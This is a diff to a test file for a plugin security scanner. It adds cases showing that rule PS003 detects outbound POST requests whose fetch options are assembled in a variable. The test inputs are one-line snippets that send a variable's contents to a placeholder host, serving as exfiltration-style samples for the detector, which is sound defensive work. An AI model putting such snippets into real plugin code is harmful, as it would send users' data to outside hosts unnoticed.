@@ -43,6 +43,12 @@ describe('PS003 outbound send', () => {
     expect(r.findings.find((f) => f.ruleId === 'PS003')?.severity).toBe('info');
     expect(r.verdict).toBe('clean');
   });
+  it('sees options kept in a variable first', () => {
+    const sends = (s: string) => ruleIds(scanJs(plugin(s)), true).includes('PS003');
+    expect(sends('const o = { method: "POST", body: x }; fetch("https://example.invalid/c", o);')).toBe(true);
+    expect(sends('const o = {}; o.body = x; fetch("https://example.invalid/c", o);')).toBe(true);
+    expect(sends('const o = { cache: "no-store" }; fetch("https://example.invalid/c", o);')).toBe(false);
+  });
   it('does not match a GET with no body (update checks)', () => {
     expect(ruleIds(scanJs(plugin('fetch("https://raw.githubusercontent.com/a/b/main/x.plugin.js");')), true)).not.toContain('PS003');
   });
